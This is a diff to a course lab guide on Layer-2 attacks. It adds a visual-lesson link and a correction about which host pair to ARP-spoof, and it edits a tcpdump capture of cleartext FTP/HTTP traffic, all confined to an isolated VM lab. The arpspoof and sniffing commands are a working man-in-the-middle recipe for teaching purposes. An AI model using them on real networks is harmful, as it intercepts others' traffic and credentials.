@@ -1,5 +1,7 @@
 # Week 14 · Layer-2 & LAN attacks — Lab
 
+> 🚪 **Start here:** open [`visual-lesson.html`](visual-lesson.html) in a browser, or in VS Code with Microsoft's **Live Preview**. GitHub shows HTML as source, so use the animations below there. Every command with its flags: [`06-commands.md`](06-commands.md).
+
 > Time: ~60–75 min. **⚠ RULES OF ENGAGEMENT — read first.** Every attack here redirects or floods traffic. Run it **only** on your isolated host-only lab (`192.168.56.0/24`), with **all three VMs** powered on. ARP/DHCP attacks on any network you don't own are illegal and disruptive. Snapshot the VMs first.
 
 This is the first week that needs the **whole lab on the shared wire**: Kali `.10` (attacker), Metasploitable `.20`, Ubuntu `.30` (victim). The host-only network *is* your Layer-2 segment.
@@ -104,11 +106,19 @@ ip neigh show 192.168.56.1            # AFTER: gateway = 08:00:27:de:ad:be  (KAL
 
 ### B4 · Read what flows through you (ties to Week 13)
 
+> [!IMPORTANT]
+> **Spoof the right pair.** `.20` is on the same network as the victim, so victim → `.20` traffic never goes to the gateway. The B2 pair (`.30` ↔ `.1`) will **not** show this FTP login. Stop it, then spoof `.30` ↔ `.20`:
+>
+> ```bash
+> sudo arpspoof -i eth1 -t 192.168.56.30 192.168.56.20     # shell 1
+> sudo arpspoof -i eth1 -t 192.168.56.20 192.168.56.30     # shell 2
+> ```
+
 With the MITM up, capture on Kali while the victim uses a **cleartext** service:
 
 ```
 ▶ Kali 192.168.56.10
-sudo tcpdump -i eth1 -A 'tcp port 21 or tcp port 80' -w mitm.pcap
+sudo tcpdump -i eth1 'tcp port 21 or tcp port 80' -w mitm.pcap
 ```
 ```
 ▶ on VICTIM .30   (generate victim traffic)
